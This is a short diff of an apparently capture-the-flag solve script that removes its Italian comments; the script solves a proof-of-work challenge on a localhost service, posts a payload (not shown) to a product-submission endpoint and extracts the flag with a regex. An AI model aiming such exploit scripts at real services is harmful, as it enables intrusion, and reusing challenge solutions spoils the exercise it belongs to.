@@ -7,7 +7,6 @@ URL = "http://localhost:41782"
 
 s = requests.Session()
 
-# 1. Richiede e risolve la PoW
 c = s.get(f"{URL}/pow/challenge").json()
 target = 1 << (256 - c["difficulty"])
 n = 0
@@ -17,7 +16,6 @@ while int.from_bytes(
 ) >= target:
     n += 1
 
-# 2. Invia il payload
 r = s.post(
     f"{URL}/submit-product",
     json={
@@ -36,7 +34,6 @@ r = s.post(
 r.raise_for_status()
 print(r.text)
 
-# 3. Estrae la flag dalla risposta
 m = re.search(r"flag\{[^}]+\}", r.text, re.IGNORECASE)
 if m:
     print("FLAG:", m.group())
